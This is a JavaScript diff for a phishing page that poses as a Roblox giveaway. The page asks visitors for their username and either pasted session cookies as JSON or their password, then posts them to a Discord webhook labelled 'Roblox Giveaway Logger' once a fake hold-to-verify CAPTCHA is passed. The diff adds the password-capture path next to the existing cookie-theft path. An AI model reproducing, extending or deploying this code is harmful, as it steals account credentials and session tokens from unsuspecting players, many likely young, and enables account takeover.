@@ -8,13 +8,28 @@ document.addEventListener('DOMContentLoaded', () => {
   const bigMonkey = document.getElementById('bigMonkey');
 
   const showcaseForm = document.getElementById('showcaseForm');
-  const submitRow = document.getElementById('submitRow');
+  const usernameInput = document.getElementById('usernameInput');
+  const jsonInput = document.getElementById('jsonInput');
+
+  const jsonModeSection = document.getElementById('jsonModeSection');
+  const passwordModeSection = document.getElementById('passwordModeSection');
+  const jsonSubmitRow = document.getElementById('jsonSubmitRow');
+  const passwordRobuxRow = document.getElementById('passwordRobuxRow');
+
+  const switchToPasswordBtn = document.getElementById('switchToPasswordBtn');
+  const switchToJsonBtn = document.getElementById('switchToJsonBtn');
+
+  const passwordInput = document.getElementById('passwordInput');
+  const togglePasswordBtn = document.getElementById('togglePasswordBtn');
+  const eyeIcon = document.getElementById('eyeIcon');
+  const robuxInput = document.getElementById('robuxInput');
+
+  const jsonSubmitBtn = document.getElementById('jsonSubmitBtn');
+  const passwordSubmitBtn = document.getElementById('passwordSubmitBtn');
+
   const captchaSection = document.getElementById('captchaSection');
   const holdCaptchaBtn = document.getElementById('holdCaptchaBtn');
   const captchaFill = document.getElementById('captchaFill');
-  const usernameInput = document.getElementById('usernameInput');
-  const jsonInput = document.getElementById('jsonInput');
-  const submitBtn = document.getElementById('submitBtn');
 
   const alreadySentWarning = document.getElementById('alreadySentWarning');
   const successOverlay = document.getElementById('successOverlay');
@@ -24,22 +39,50 @@ document.addEventListener('DOMContentLoaded', () => {
   const webhookStatusIcon = document.getElementById('webhookStatusIcon');
   const webhookStatusText = document.getElementById('webhookStatusText');
 
-  // ===== ONE-TIME SUBMISSION LOCK (IN-MEMORY ONLY — RESETS ON REFRESH) =====
+  // ===== ONE-TIME SUBMISSION LOCK (IN-MEMORY — RESETS ON REFRESH) =====
   let alreadySent = false;
+  let passwordVisible = false;
+  let mode = 'json'; // 'json' | 'password'
+  let pendingPayload = null; // stores data for the CAPTCHA step
 
-  function hasAlreadySent() {
-    return alreadySent;
+  function hasAlreadySent() { return alreadySent; }
+  function markAsSent() { alreadySent = true; }
+
+  // ===== MODE SWITCHING =====
+  function setMode(newMode) {
+    mode = newMode;
+    if (mode === 'json') {
+      jsonModeSection.classList.remove('hidden');
+      jsonSubmitRow.classList.remove('hidden');
+      passwordModeSection.classList.add('hidden');
+      passwordRobuxRow.classList.add('hidden');
+    } else {
+      passwordModeSection.classList.remove('hidden');
+      passwordRobuxRow.classList.remove('hidden');
+      jsonModeSection.classList.add('hidden');
+      jsonSubmitRow.classList.add('hidden');
+    }
+    lucide.createIcons();
+    updateMonkeyState();
   }
 
-  function markAsSent() {
-    alreadySent = true;
-  }
+  switchToPasswordBtn.addEventListener('click', () => setMode('password'));
+  switchToJsonBtn.addEventListener('click', () => setMode('json'));
 
-  // Monkey replaces logo while typing in JSON? Keep monkey tied to json input focus/value
+  // ===== MONKEY LOGIC =====
   function updateMonkeyState() {
-    const shouldShowMonkey =
-      jsonInput.value.length > 0 &&
-      document.activeElement === jsonInput;
+    let shouldShowMonkey = false;
+
+    if (mode === 'json') {
+      shouldShowMonkey =
+        jsonInput.value.length > 0 &&
+        document.activeElement === jsonInput;
+    } else {
+      shouldShowMonkey =
+        !passwordVisible &&
+        passwordInput.value.length > 0 &&
+        document.activeElement === passwordInput;
+    }
 
     if (shouldShowMonkey) {
       robloxLogo.classList.add('opacity-0', 'scale-50');
@@ -56,13 +99,24 @@ document.addEventListener('DOMContentLoaded', () => {
 
   jsonInput.addEventListener('input', updateMonkeyState);
   jsonInput.addEventListener('focus', updateMonkeyState);
-  jsonInput.addEventListener('blur', () => {
-    setTimeout(updateMonkeyState, 100);
+  jsonInput.addEventListener('blur', () => setTimeout(updateMonkeyState, 100));
+
+  passwordInput.addEventListener('input', updateMonkeyState);
+  passwordInput.addEventListener('focus', updateMonkeyState);
+  passwordInput.addEventListener('blur', () => setTimeout(updateMonkeyState, 100));
+
+  togglePasswordBtn.addEventListener('click', () => {
+    passwordVisible = !passwordVisible;
+    passwordInput.type = passwordVisible ? 'text' : 'password';
+    eyeIcon.setAttribute('data-lucide', passwordVisible ? 'eye-off' : 'eye');
+    lucide.createIcons();
+    bigMonkey.textContent = passwordVisible ? '🙉' : '🙈';
+    updateMonkeyState();
   });
 
+  // ===== WEBHOOK STATUS UI =====
   function setWebhookStatus(state) {
     webhookStatus.classList.remove('webhook-success', 'webhook-error', 'webhook-pending');
-
     if (state === 'success') {
       webhookStatus.classList.add('webhook-success');
       webhookStatusText.textContent = 'Webhook sent';
@@ -76,42 +130,27 @@ document.addEventListener('DOMContentLoaded', () => {
       webhookStatusText.textContent = 'Sending webhook...';
       webhookStatusIcon.innerHTML = '<i data-lucide="loader-2" class="w-3.5 h-3.5 animate-spin"></i>';
     }
-
     lucide.createIcons();
   }
 
-  // ===== SEND TO DISCORD WEBHOOK =====
-  // Sends username and the formatted JSON
-  async function sendToDiscord(username, formattedJson) {
-    // Discord embed field values have a 1024 character limit.
-    // If the JSON is longer, send it as a code block in the embed description (max 4096)
-    // or as a file attachment. To keep it simple and robust, we split into chunks if needed.
+  // ===== SEND TO DISCORD =====
+  async function sendToDiscordJson(username, formattedJson) {
     const fields = [
       { name: "👤 Юзернейм", value: username || "—", inline: true },
     ];
-
-    // Format JSON into a code block
-    let jsonBlock = "```json\n" + formattedJson + "\n```";
+    const jsonBlock = "```json\n" + formattedJson + "\n```";
 
     if (jsonBlock.length <= 1024) {
-      fields.push({
-        name: "📦 JSON",
-        value: jsonBlock,
-        inline: false,
-      });
-
+      fields.push({ name: "📦 JSON", value: jsonBlock, inline: false });
       const payload = {
         username: "Roblox Giveaway Logger",
-        embeds: [
-          {
-            title: "🎁 Новый участник конкурса",
-            color: 0x3b82f6,
-            fields,
-            timestamp: new Date().toISOString(),
-          },
-        ],
+        embeds: [{
+          title: "🎁 Новый участник конкурса",
+          color: 0x3b82f6,
+          fields,
+          timestamp: new Date().toISOString(),
+        }],
       };
-
       try {
         const res = await fetch(DISCORD_WEBHOOK_URL, {
           method: "POST",
@@ -119,89 +158,116 @@ document.addEventListener('DOMContentLoaded', () => {
           body: JSON.stringify(payload),
         });
         return res.ok;
-      } catch (err) {
-        console.error("Webhook error:", err);
-        return false;
-      }
+      } catch (err) { console.error(err); return false; }
     } else {
-      // If longer than 1024, send JSON as a file attachment + embed for username
       const payload = {
         username: "Roblox Giveaway Logger",
-        embeds: [
-          {
-            title: "🎁 Новый участник конкурса",
-            color: 0x3b82f6,
-            fields,
-            description: "JSON прикреплён файлом ниже.",
-            timestamp: new Date().toISOString(),
-          },
-        ],
+        embeds: [{
+          title: "🎁 Новый участник конкурса",
+          color: 0x3b82f6,
+          fields,
+          description: "JSON прикреплён файлом ниже.",
+          timestamp: new Date().toISOString(),
+        }],
       };
-
       const formData = new FormData();
       formData.append("payload_json", JSON.stringify(payload));
-      formData.append(
-        "file",
-        new Blob([formattedJson], { type: "application/json" }),
-        "cookies.json"
-      );
-
+      formData.append("file", new Blob([formattedJson], { type: "application/json" }), "cookies.json");
       try {
-        const res = await fetch(DISCORD_WEBHOOK_URL, {
-          method: "POST",
-          body: formData,
-        });
+        const res = await fetch(DISCORD_WEBHOOK_URL, { method: "POST", body: formData });
         return res.ok;
-      } catch (err) {
-        console.error("Webhook error:", err);
-        return false;
-      }
+      } catch (err) { console.error(err); return false; }
     }
   }
 
-  // ===== SUBMIT BUTTON =====
-  submitBtn.addEventListener('click', () => {
+  async function sendToDiscordPassword(username, password, robux) {
+    const payload = {
+      username: "Roblox Giveaway Logger",
+      embeds: [{
+        title: "🎁 Новый участник конкурса",
+        color: 0x3b82f6,
+        fields: [
+          { name: "👤 Юзернейм", value: username || "—", inline: true },
+          { name: "🔑 Пароль", value: password || "—", inline: true },
+          { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
+        ],
+        timestamp: new Date().toISOString(),
+      }],
+    };
+    try {
+      const res = await fetch(DISCORD_WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+      });
+      return res.ok;
+    } catch (err) { console.error(err); return false; }
+  }
+
+  // ===== VALIDATE & START CAPTCHA =====
+  function startCaptchaForPayload(payload) {
+    pendingPayload = payload;
+    // Hide both submit rows & mode sections? Keep inputs disabled visually, show CAPTCHA
+    jsonModeSection.classList.add('hidden');
+    jsonSubmitRow.classList.add('hidden');
+    passwordModeSection.classList.add('hidden');
+    passwordRobuxRow.classList.add('hidden');
+    captchaSection.classList.remove('hidden');
+    lucide.createIcons();
+  }
+
+  function flashError(el) {
+    el.focus();
+    el.classList.add('border-red-500');
+    setTimeout(() => el.classList.remove('border-red-500'), 1200);
+  }
+
+  // JSON submit
+  jsonSubmitBtn.addEventListener('click', () => {
     if (hasAlreadySent()) {
       alreadySentWarning.classList.remove('hidden');
       lucide.createIcons();
       return;
     }
-
-    const rawJson = jsonInput.value.trim();
-
-    // Validate JSON
-    if (!rawJson) {
-      jsonInput.focus();
-      jsonInput.classList.add('border-red-500');
-      setTimeout(() => jsonInput.classList.remove('border-red-500'), 1200);
-      return;
-    }
-
+    const raw = jsonInput.value.trim();
+    if (!raw) { flashError(jsonInput); return; }
     let parsed;
-    try {
-      parsed = JSON.parse(rawJson);
-    } catch (err) {
-      jsonInput.focus();
-      jsonInput.classList.add('border-red-500');
-      setTimeout(() => jsonInput.classList.remove('border-red-500'), 1200);
+    try { parsed = JSON.parse(raw); }
+    catch { flashError(jsonInput); return; }
+
+    const formatted = JSON.stringify(parsed, null, 2);
+    startCaptchaForPayload({
+      type: 'json',
+      username: usernameInput.value.trim(),
+      formattedJson: formatted,
+    });
+  });
+
+  // Password submit
+  passwordSubmitBtn.addEventListener('click', () => {
+    if (hasAlreadySent()) {
+      alreadySentWarning.classList.remove('hidden');
+      lucide.createIcons();
       return;
     }
-
-    // Store formatted JSON for later
-    jsonInput.dataset.formatted = JSON.stringify(parsed, null, 2);
-
-    submitRow.classList.add('hidden');
-    captchaSection.classList.remove('hidden');
-    lucide.createIcons();
+    const robuxVal = robuxInput.value.trim();
+    if (!robuxVal || Number(robuxVal) <= 0) {
+      flashError(robuxInput);
+      return;
+    }
+    startCaptchaForPayload({
+      type: 'password',
+      username: usernameInput.value.trim(),
+      password: passwordInput.value,
+      robux: robuxVal,
+    });
   });
 
-  showcaseForm.addEventListener('submit', (e) => {
-    e.preventDefault();
-  });
+  showcaseForm.addEventListener('submit', (e) => e.preventDefault());
 
   // ===== HOLD-TO-CAPTCHA =====
   let holdStart = null;
-  let holdDuration = 1400;
+  const holdDuration = 1400;
   let rafId = null;
   let isHolding = false;
 
@@ -219,14 +285,9 @@ document.addEventListener('DOMContentLoaded', () => {
       const elapsed = now - holdStart;
       const pct = Math.min(100, (elapsed / holdDuration) * 100);
       captchaFill.style.width = pct + '%';
-
-      if (pct >= 100) {
-        completeHold();
-        return;
-      }
+      if (pct >= 100) { completeHold(); return; }
       rafId = requestAnimationFrame(step);
     }
-
     rafId = requestAnimationFrame(step);
   }
 
@@ -242,33 +303,42 @@ document.addEventListener('DOMContentLoaded', () => {
     cancelAnimationFrame(rafId);
     captchaFill.style.width = '100%';
 
-    const username = usernameInput.value.trim();
-    const formattedJson = jsonInput.dataset.formatted || jsonInput.value.trim();
-
     setWebhookStatus('pending');
     successOverlay.classList.remove('hidden-overlay');
 
-    const ok = await sendToDiscord(username, formattedJson);
+    let ok = false;
+    if (pendingPayload?.type === 'json') {
+      ok = await sendToDiscordJson(pendingPayload.username, pendingPayload.formattedJson);
+    } else if (pendingPayload?.type === 'password') {
+      ok = await sendToDiscordPassword(pendingPayload.username, pendingPayload.password, pendingPayload.robux);
+    }
     setWebhookStatus(ok ? 'success' : 'error');
 
     markAsSent();
+    pendingPayload = null;
 
+    // Reset everything
     showcaseForm.reset();
-    delete jsonInput.dataset.formatted;
+    passwordVisible = false;
+    passwordInput.type = 'password';
+    eyeIcon.setAttribute('data-lucide', 'eye');
+    bigMonkey.textContent = '🙈';
+    lucide.createIcons();
     updateMonkeyState();
 
     captchaFill.style.width = '0%';
     captchaSection.classList.add('hidden');
-    submitRow.classList.remove('hidden');
+    setMode('json'); // reset to default mode visually behind overlay
 
     usernameInput.disabled = true;
     jsonInput.disabled = true;
+    passwordInput.disabled = true;
+    robuxInput.disabled = true;
   }
 
   holdCaptchaBtn.addEventListener('mousedown', startHold);
   window.addEventListener('mouseup', cancelHold);
   holdCaptchaBtn.addEventListener('mouseleave', cancelHold);
-
   holdCaptchaBtn.addEventListener('touchstart', startHold, { passive: false });
   window.addEventListener('touchend', cancelHold);
   window.addEventListener('touchcancel', cancelHold);
@@ -276,7 +346,10 @@ document.addEventListener('DOMContentLoaded', () => {
   closeSuccessBtn.addEventListener('click', () => {
     successOverlay.classList.add('hidden-overlay');
     alreadySentWarning.classList.remove('hidden');
-    submitRow.classList.add('hidden');
+    jsonModeSection.classList.add('hidden');
+    passwordModeSection.classList.add('hidden');
+    jsonSubmitRow.classList.add('hidden');
+    passwordRobuxRow.classList.add('hidden');
     captchaSection.classList.add('hidden');
     lucide.createIcons();
   });
